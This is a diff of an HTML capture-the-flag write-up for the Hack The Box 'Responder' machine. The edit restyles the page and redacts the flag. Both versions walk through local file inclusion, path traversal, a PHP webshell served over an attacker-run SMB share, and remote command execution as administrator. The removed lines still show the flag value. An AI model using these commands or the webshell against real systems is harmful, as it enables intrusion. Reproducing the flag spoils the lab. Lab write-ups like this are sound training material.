@@ -12,12 +12,12 @@
 <body>
   <!-- Navbar -->
   <header>
-    <nav class="navbar">
+    <nav class="navbar" role="navigation" aria-label="Main navigation">
       <span class="logo">HTB Writeups</span>
       <div class="nav-links">
         <a href="index.html">Home</a>
-        <a href="about.html">About</a>
-        <a href="https://github.com" target="_blank" rel="noopener">GitHub</a>
+        <a href="responder.html" aria-current="page">Responder</a>
+        <a href="https://github.com" target="_blank" rel="noopener noreferrer">GitHub</a>
       </div>
     </nav>
   </header>
@@ -34,7 +34,7 @@
         </tr>
         <tr>
           <th>OS</th>
-          <td>Windows 🪟</td>
+          <td>Windows</td>
         </tr>
         <tr>
           <th>Difficulty</th>
@@ -42,15 +42,11 @@
         </tr>
         <tr>
           <th>Target IP</th>
-          <td>10.129.167.22</td>
+          <td><code>10.129.167.22</code></td>
         </tr>
         <tr>
           <th>Attack IP</th>
-          <td>10.10.14.56</td>
-        </tr>
-        <tr>
-          <th>Flag</th>
-          <td><code class="flag spoiler">ea81b7afddd03efaa0945333ed147fac</code></td>
+          <td><code>10.10.14.56</code></td>
         </tr>
       </table>
     </div>
@@ -80,7 +76,13 @@
 
       <h3>Nmap Scan</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> nmap -sC -sV 10.129.167.22</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> nmap -sC -sV 10.129.167.22</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -89,49 +91,57 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Scan Results</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: nmap scan results showing open ports</div>
+          <div class="screen-content">Screenshot: nmap scan output showing open ports</div>
         </div>
       </figure>
 
       <h3>Open Ports</h3>
-      <table>
-        <thead>
-          <tr>
-            <th>Port</th>
-            <th>Service</th>
-            <th>Version</th>
-          </tr>
-        </thead>
-        <tbody>
-          <tr>
-            <td>80/tcp</td>
-            <td>HTTP</td>
-            <td>Apache 2.4.52 (Win64) PHP/8.1.1</td>
-          </tr>
-          <tr>
-            <td>5985/tcp</td>
-            <td>WinRM</td>
-            <td>Microsoft Windows Remote Management</td>
-          </tr>
-          <tr>
-            <td>7680/tcp</td>
-            <td>pando-pub</td>
-            <td>&mdash;</td>
-          </tr>
-        </tbody>
-      </table>
+      <div class="table-wrapper">
+        <table>
+          <thead>
+            <tr>
+              <th>Port</th>
+              <th>Service</th>
+              <th>Version</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><code>80/tcp</code></td>
+              <td>HTTP</td>
+              <td>Apache 2.4.52 (Win64) PHP/8.1.1</td>
+            </tr>
+            <tr>
+              <td><code>5985/tcp</code></td>
+              <td>WinRM</td>
+              <td>Microsoft Windows Remote Management</td>
+            </tr>
+            <tr>
+              <td><code>7680/tcp</code></td>
+              <td>pando-pub</td>
+              <td>—</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
     </section>
 
     <!-- Section 2: Local File Inclusion Discovery -->
     <section id="2-local-file-inclusion-discovery">
       <h2>2. Local File Inclusion Discovery</h2>
-      <p>The web server hosts a site that uses a language selector via a <code>page</code> parameter. This is a classic entry point for LFI testing.</p>
+      <p>The web server hosts a site with a language selector via a <code>page</code> parameter — a classic LFI entry point.</p>
 
-      <h3>Step 1: Add unika.htb to hosts file</h3>
+      <h3>Add <code>unika.htb</code> to hosts file</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> echo "10.129.167.22 unika.htb" | sudo tee -a /etc/hosts</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> echo "10.129.167.22 unika.htb" | sudo tee -a /etc/hosts</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -140,15 +150,23 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Hosts entry</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: adding unika.htb to /etc/hosts</div>
+          <div class="screen-content">Screenshot: adding unika.htb to /etc/hosts</div>
         </div>
       </figure>
 
-      <h3>Step 2: Test the language selector</h3>
+      <h3>Test the language selector</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=english.html"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=english.html"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -157,21 +175,36 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — english.html loaded</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: curl output showing english.html content</div>
+          <div class="screen-content">Screenshot: curl output showing english.html content</div>
         </div>
       </figure>
 
-      <h3>Step 3: Test with a non-existent file (confirms LFI)</h3>
+      <h3>Confirm LFI with a non-existent file</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=nonexistent.html"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=nonexistent.html"</code></pre>
       </div>
 
-      <p>The PHP warning reveals the file path, confirming the <code>include()</code> function is processing our input directly:</p>
+      <p>The PHP warning reveals the server-side file path, confirming that <code>include()</code> processes our input directly:</p>
 
       <div class="terminal-block">
-        <pre><code class="language-plaintext"><span class="syntax-output">Warning: include(C:\xampp\htdocs\index.php): Failed to open stream in C:\xampp\htdocs\index.php on line 11</span></code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">PHP ERROR</span>
+        </div>
+        <pre><code class="terminal-output"><span class="syntax-output">Warning: include(C:\xampp\htdocs\index.php): Failed to open stream
+  in C:\xampp\htdocs\index.php on line 11</span></code></pre>
       </div>
     </section>
 
@@ -182,7 +215,16 @@
 
       <h3>Base64-encoded source extraction</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=php://filter/convert.base64-encode/resource=index.php" | base64 -d</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=php://filter/convert.base64-encode/resource=index.php" \
+    | base64 -d</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -191,31 +233,40 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Source decoded</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: PHP source code showing include($_GET['page'])</div>
+          <div class="screen-content">Screenshot: PHP source code showing include($_GET['page'])</div>
         </div>
       </figure>
 
       <h3>Vulnerable Code</h3>
-      <p>The application uses an <code>include()</code> statement with unsanitized user input:</p>
+      <p>The application uses <code>include()</code> with unsanitized user input — the classic LFI pattern:</p>
+
       <div class="terminal-block">
-        <pre><code class="language-php"><span class="syntax-php-keyword">&lt;?php</span>
-<span class="syntax-php-variable">$domain</span> = <span class="syntax-php-string">"unika.htb"</span>;
-<span class="syntax-php-keyword">if</span>(<span class="syntax-php-variable">$_SERVER</span>[<span class="syntax-php-string">'SERVER_NAME'</span>] != <span class="syntax-php-variable">$domain</span>) {
-  <span class="syntax-php-keyword">echo</span> <span class="syntax-php-string">'&lt;meta http-equiv="refresh" content="0;url=http://unika.htb/"&gt;'</span>;
-  <span class="syntax-php-keyword">die</span>();
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">PHP — index.php</span>
+        </div>
+        <pre><code><span class="syntax-php-tag">&lt;?php</span>
+<span class="syntax-variable">$domain</span> = <span class="syntax-string">"unika.htb"</span>;
+<span class="syntax-keyword">if</span>(<span class="syntax-variable">$_SERVER</span>[<span class="syntax-string">'SERVER_NAME'</span>] != <span class="syntax-variable">$domain</span>) {
+  <span class="syntax-keyword">echo</span> <span class="syntax-string">'&lt;meta http-equiv="refresh" content="0;url=http://unika.htb/"&gt;'</span>;
+  <span class="syntax-keyword">die</span>();
 }
-<span class="syntax-php-keyword">if</span>(!<span class="syntax-php-keyword">isset</span>(<span class="syntax-php-variable">$_GET</span>[<span class="syntax-php-string">'page'</span>])) {
-  <span class="syntax-php-keyword">include</span>(<span class="syntax-php-string">"./english.html"</span>);
+<span class="syntax-keyword">if</span>(!<span class="syntax-keyword">isset</span>(<span class="syntax-variable">$_GET</span>[<span class="syntax-string">'page'</span>])) {
+  <span class="syntax-keyword">include</span>(<span class="syntax-string">"./english.html"</span>);
 }
-<span class="syntax-php-keyword">else</span> {
-  <span class="syntax-php-keyword">include</span>(<span class="syntax-php-variable">$_GET</span>[<span class="syntax-php-string">'page'</span>]);   <span class="syntax-php-comment">// &lt;-- LFI vulnerability</span>
+<span class="syntax-keyword">else</span> {
+  <span class="syntax-keyword">include</span>(<span class="syntax-variable">$_GET</span>[<span class="syntax-string">'page'</span>]);   <span class="syntax-comment">// &lt;-- LFI vulnerability</span>
 }
-<span class="syntax-php-keyword">?&gt;</span></code></pre>
+<span class="syntax-php-tag">?&gt;</span></code></pre>
       </div>
 
-      <p>The vulnerability is on the line with <code>include($_GET['page'])</code>. No sanitization, no whitelist, no path restriction.</p>
+      <div class="callout warning">
+        <strong>Vulnerability:</strong> <code>include($_GET['page'])</code> on line 13. No sanitization, no whitelist, no path restriction. Any file or URL can be included.
+      </div>
     </section>
 
     <!-- Section 4: Reading System Files via Path Traversal -->
@@ -223,9 +274,17 @@
       <h2>4. Reading System Files via Path Traversal</h2>
       <p>Before achieving code execution, confirm path traversal works by reading Windows system files.</p>
 
-      <h3>4.1 Read Windows System File (win.ini)</h3>
+      <h3>Read win.ini</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=../../Windows/win.ini"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=../../Windows/win.ini"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -234,15 +293,23 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — win.ini</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: win.ini content — [fonts], [extensions], [files], [Mail] sections</div>
+          <div class="screen-content">Screenshot: win.ini content — [fonts], [extensions], [files], [Mail] sections</div>
         </div>
       </figure>
 
-      <h3>4.2 Read Apache Error Log</h3>
+      <h3>Read Apache Error Log</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=../../xampp/apache/logs/error.log"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=../../xampp/apache/logs/error.log"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -251,9 +318,9 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Apache error log</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: Apache error log showing server details and prior UNC path injection attempts</div>
+          <div class="screen-content">Screenshot: Apache error log showing prior UNC path injection attempts</div>
         </div>
       </figure>
     </section>
@@ -261,11 +328,17 @@
     <!-- Section 5: UNC Path Injection -->
     <section id="5-unc-path-injection">
       <h2>5. UNC Path Injection</h2>
-      <p>On Windows, PHP's <code>include()</code> accepts UNC paths: <code>\\server\share\file</code>. We can host a PHP webshell on an SMB share and include it remotely.</p>
+      <p>On Windows, PHP's <code>include()</code> accepts UNC paths: <code>\\server\share\file</code>. We host a PHP webshell on an SMB share and include it remotely.</p>
 
-      <h3>5.1 Create the PHP Webshell</h3>
+      <h3>Create the PHP Webshell</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> mkdir -p /tmp/smb
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> mkdir -p /tmp/smb
 <span class="terminal-prompt">$</span> echo '&lt;?php system($_GET["cmd"]); ?&gt;' &gt; /tmp/smb/shell.txt</code></pre>
       </div>
 
@@ -275,16 +348,22 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Webshell created</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: creating /tmp/smb/ directory and shell.txt file</div>
+          <div class="screen-content">Screenshot: creating /tmp/smb/ directory and shell.txt</div>
         </div>
       </figure>
 
-      <h3>5.2 Set Up Port Forwarding with socat</h3>
-      <p>On Linux, privileged ports below 1024 require root. We forward port 445 to a high port using socat:</p>
+      <h3>Set Up Port Forwarding with socat</h3>
+      <p>On Linux, privileged ports below 1024 require root. Forward port 445 to a high port:</p>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> socat TCP-LISTEN:445,fork,reuseaddr TCP:127.0.0.1:8445 &amp;</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> socat TCP-LISTEN:445,fork,reuseaddr TCP:127.0.0.1:8445 &amp;</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -293,15 +372,21 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Port forward</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: running socat to forward port 445 to 8445</div>
+          <div class="screen-content">Screenshot: running socat to forward port 445 to 8445</div>
         </div>
       </figure>
 
-      <h3>5.3 Start the SMB Server</h3>
+      <h3>Start the SMB Server</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> impacket-smbserver -ip 0.0.0.0 -port 8445 -smb2support share /tmp/smb</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> impacket-smbserver -ip 0.0.0.0 -port 8445 -smb2support share /tmp/smb</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -310,25 +395,33 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — SMB server</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: impacket-smbserver running</div>
+          <div class="screen-content">Screenshot: impacket-smbserver running and listening</div>
         </div>
       </figure>
 
       <div class="callout warning">
-        <strong>⚠️ Keep this terminal open.</strong> The SMB server must stay running for the exploit to work.
+        <strong>⚠ Keep this terminal open.</strong> The SMB server must stay running for the exploit to work. Open a separate terminal for the next steps.
       </div>
     </section>
 
     <!-- Section 6: Remote Code Execution -->
     <section id="6-remote-code-execution">
       <h2>6. Remote Code Execution</h2>
-      <p>Now we include our webshell via the UNC path. Open a <strong>new terminal</strong> for these commands (keep the SMB server running).</p>
+      <p>Include the webshell via UNC path in a <strong>new terminal</strong> (keep SMB server running).</p>
 
-      <h3>6.1 Verify RCE — whoami</h3>
+      <h3>Verify RCE — whoami</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=whoami"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=whoami"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -337,17 +430,27 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — RCE confirmed</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: RCE output showing "responder\administrator"</div>
+          <div class="screen-content">Screenshot: RCE output showing "responder\administrator"</div>
         </div>
       </figure>
 
-      <p>We are running as <code>responder\administrator</code> — full administrative access on the target.</p>
+      <div class="callout success">
+        <strong>RCE achieved:</strong> Running as <code>responder\administrator</code> — full administrative access on the target.
+      </div>
 
-      <h3>6.2 List Users</h3>
+      <h3>List Users</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=dir+C:\Users"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=dir+C:\Users"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -356,15 +459,23 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — User directories</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: directory listing of C:\Users showing Administrator, mike, Public</div>
+          <div class="screen-content">Screenshot: directory listing showing Administrator, mike, Public</div>
         </div>
       </figure>
 
-      <h3>6.3 System Info (optional)</h3>
+      <h3>System Info <span style="color: var(--text-secondary); font-size: 0.8rem; font-weight: 400;">(optional)</span></h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=systeminfo"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=systeminfo"</code></pre>
       </div>
     </section>
 
@@ -372,9 +483,17 @@
     <section id="7-flag-capture">
       <h2>7. Flag Capture</h2>
 
-      <h3>7.1 Check Administrator's Desktop</h3>
+      <h3>Check Administrator's Desktop</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=dir+C:\Users\Administrator\Desktop"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=dir+C:\Users\Administrator\Desktop"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -383,15 +502,23 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Administrator Desktop</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: Administrator Desktop showing 0 files</div>
+          <div class="screen-content">Screenshot: Administrator Desktop showing 0 files</div>
         </div>
       </figure>
 
-      <h3>7.2 Check mike's Desktop</h3>
+      <h3>Check mike's Desktop</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=dir+C:\Users\mike\Desktop"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=dir+C:\Users\mike\Desktop"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -400,15 +527,23 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — mike's Desktop</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: mike's Desktop showing flag.txt, 32 bytes</div>
+          <div class="screen-content">Screenshot: mike's Desktop showing flag.txt, 32 bytes</div>
         </div>
       </figure>
 
-      <h3>7.3 Read the Flag</h3>
+      <h3>Read the Flag</h3>
       <div class="terminal-block">
-        <pre><code class="language-bash"><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" -H "Host: unika.htb" "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=type+C:\Users\mike\Desktop\flag.txt"</code></pre>
+        <div class="terminal-titlebar">
+          <span class="dot red"></span>
+          <span class="dot yellow"></span>
+          <span class="dot green"></span>
+          <span class="title-label">BASH</span>
+        </div>
+        <pre><code><span class="terminal-prompt">$</span> curl -s --resolve "unika.htb:80:10.129.167.22" \
+    -H "Host: unika.htb" \
+    "http://unika.htb/?page=%5C%5C10.10.14.56%5Cshare%5Cshell.txt&amp;cmd=type+C:\Users\mike\Desktop\flag.txt"</code></pre>
       </div>
 
       <figure class="screenshot">
@@ -417,92 +552,88 @@
             <span class="dot red"></span>
             <span class="dot yellow"></span>
             <span class="dot green"></span>
-            <span class="title">TERMINAL</span>
+            <span class="title">TERMINAL — Flag retrieved</span>
           </div>
-          <div class="screen-content">🖼️ Screenshot: flag output</div>
+          <div class="screen-content">Screenshot: flag output (redacted in screenshot)</div>
         </div>
       </figure>
 
-      <h3>Flag</h3>
-      <p>
-        <code class="flag spoiler">ea81b7afddd03efaa0945333ed147fac</code>
-        <span style="color: var(--text-secondary); font-size: 0.85rem; margin-left: 0.5rem;">(hover to reveal)</span>
-      </p>
+      <p>The flag was successfully retrieved from <code>C:\Users\mike\Desktop\flag.txt</code>.</p>
+
+      <div class="callout info">
+        <strong>Note:</strong> The flag value is intentionally not displayed here. Capture and submit it from your own instance.
+      </div>
     </section>
 
     <!-- Section 8: Attack Chain Summary -->
     <section id="8-attack-chain-summary">
       <h2>8. Attack Chain Summary</h2>
-      <p>The full attack flow from initial recon to flag capture:</p>
+      <p>The full attack flow from initial reconnaissance to flag capture:</p>
 
       <div class="attack-chain">
-┌─────────────────────────────────────────────────────────┐
-│  1. LFI Discovery                                       │
-│     http://unika.htb/?page=english.html                 │
-│     → include($_GET['page']) without sanitization       │
-└─────────────────────────┬───────────────────────────────┘
-                          ▼
-┌─────────────────────────────────────────────────────────┐
-│  2. UNC Path Injection                                  │
-│     Windows PHP accepts \\server\share\file paths       │
-│     → SMB connection to attacker machine                │
-└─────────────────────────┬───────────────────────────────┘
-                          ▼
-┌─────────────────────────────────────────────────────────┐
-│  3. SMB Server + Webshell                               │
-│     impacket-smbserver hosting shell.txt                │
-│     → &lt;?php system($_GET["cmd"]); ?&gt;                    │
-└─────────────────────────┬───────────────────────────────┘
-                          ▼
-┌─────────────────────────────────────────────────────────┐
-│  4. Remote Code Execution                               │
-│     curl ... &amp;cmd=whoami                                │
-│     → responder\administrator                           │
-└─────────────────────────┬───────────────────────────────┘
-                          ▼
-┌─────────────────────────────────────────────────────────┐
-│  5. Flag                                                │
-│     C:\Users\mike\Desktop\flag.txt                      │
-│     → ea81b7afddd03efaa0945333ed147fac                  │
-└─────────────────────────────────────────────────────────┘
+<span class="step">1. LFI Discovery</span>
+   http://unika.htb/?page=english.html
+   → include($_GET['page']) without sanitization
+          │
+          ▼
+<span class="step">2. UNC Path Injection</span>
+   Windows PHP accepts \\server\share\file paths
+   → SMB connection to attacker machine
+          │
+          ▼
+<span class="step">3. SMB Server + Webshell</span>
+   impacket-smbserver hosting shell.txt
+   → &lt;?php system($_GET["cmd"]); ?&gt;
+          │
+          ▼
+<span class="step">4. Remote Code Execution</span>
+   curl ... &amp;cmd=whoami
+   → <span class="accent">responder\administrator</span>
+          │
+          ▼
+<span class="step">5. Flag Captured</span>
+   C:\Users\mike\Desktop\flag.txt
+   → [redacted]
       </div>
 
       <h3>Tools Used</h3>
-      <table>
-        <thead>
-          <tr>
-            <th>Tool</th>
-            <th>Purpose</th>
-          </tr>
-        </thead>
-        <tbody>
-          <tr>
-            <td><code>nmap</code></td>
-            <td>Port scanning</td>
-          </tr>
-          <tr>
-            <td><code>curl</code></td>
-            <td>HTTP requests for LFI exploitation</td>
-          </tr>
-          <tr>
-            <td><code>socat</code></td>
-            <td>Port forwarding (445 → 8445)</td>
-          </tr>
-          <tr>
-            <td><code>impacket-smbserver</code></td>
-            <td>SMB server hosting PHP webshell</td>
-          </tr>
-        </tbody>
-      </table>
+      <div class="table-wrapper">
+        <table>
+          <thead>
+            <tr>
+              <th>Tool</th>
+              <th>Purpose</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><code>nmap</code></td>
+              <td>Port scanning and service enumeration</td>
+            </tr>
+            <tr>
+              <td><code>curl</code></td>
+              <td>HTTP requests for LFI exploitation</td>
+            </tr>
+            <tr>
+              <td><code>socat</code></td>
+              <td>Port forwarding (445 → 8445)</td>
+            </tr>
+            <tr>
+              <td><code>impacket-smbserver</code></td>
+              <td>SMB server hosting PHP webshell</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
     </section>
   </main>
 
   <!-- Back to Top -->
-  <a href="#" class="back-to-top" aria-label="Back to top">&uarr;</a>
+  <a href="#" class="back-to-top" aria-label="Back to top">↑</a>
 
   <!-- Footer -->
   <footer>
-    <p>&copy; 2026 &mdash; HTB Writeups. Built with vanilla HTML + CSS.</p>
+    <p>&copy; 2026 HTB Writeups. Built with vanilla HTML &amp; CSS.</p>
   </footer>
 </body>
 </html>
